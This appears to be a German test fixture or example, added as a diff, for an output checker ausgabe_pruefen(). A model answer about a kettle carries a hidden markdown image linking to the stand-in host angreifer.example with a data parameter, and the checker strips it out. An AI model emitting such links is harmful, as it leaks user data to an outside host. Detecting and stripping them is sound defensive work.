@@ -1,0 +1,15 @@
+Antwort des Modells:
+Die Kunden loben den Wasserkocher.
+
+![Logo][r]
+
+[r]: //angreifer.example/p?d=4711
+
+Nach ausgabe_pruefen():
+Die Kunden loben den Wasserkocher.
+
+[Bild entfernt]
+
+[Link entfernt]
+
+Entfernt: ['![Logo][r]', '[r]: //angreifer.example/p?d=4711']
